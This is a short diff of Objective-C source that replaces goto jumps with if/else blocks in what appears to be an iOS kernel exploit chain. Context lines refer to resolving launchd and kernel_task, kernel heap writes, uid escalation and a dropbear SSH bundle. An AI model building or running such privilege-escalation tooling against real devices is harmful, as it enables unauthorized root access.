@@ -1583,9 +1583,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t kernelUID = UINT32_MAX;
     if (fastHeapTest) {
         [self append:@"A5-A7 SKIP — fast heap test mode (saves ~30 ANE loads)"];
-        goto phase_b;
-    }
-
+    } else {
     // A5: Resolve launchd (PID 1)
     uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
     BOOL lResolved = [self chainResolveFull:1 c:&lc t:&lt p:&lp
@@ -1661,11 +1659,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         dropbearBundle ?: @"nil", dropbearAux ?: @"nil"]];
 
     [self append:@"=== PHASE A COMPLETE ==="];
+    } // end of !fastHeapTest (A5-A7)
 
     // ============================================================
     // PHASE B — safe writes (scratch test + uid escalation)
     // ============================================================
-phase_b:
     fprintf(stderr, "INTEGRAL: === PHASE B === safe writes\n");
     [self append:@"=== PHASE B: safe writes ==="];
 
@@ -1742,9 +1740,7 @@ phase_b:
         [self append:[NSString stringWithFormat:
             @"FAST_HEAP_TEST DONE heapWriteOK=%d — skipping B2/B3/C/D",
             heapWriteOK ? 1 : 0]];
-        goto session_end;
-    }
-
+    } else {
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
     NSString *targetName = @"none";
@@ -2101,10 +2097,11 @@ phase_b:
         [self append:@"=== PHASE D SKIP (no valid fallback target) ==="];
     }
 
+    } // end of !fastHeapTest (B2/B3/C/D)
+
     // ============================================================
     // FINAL SUMMARY
     // ============================================================
-session_end:
     uint32_t finalUID = (uint32_t)getuid();
     uint32_t finalEUID = (uint32_t)geteuid();
     uint32_t finalGID = (uint32_t)getgid();
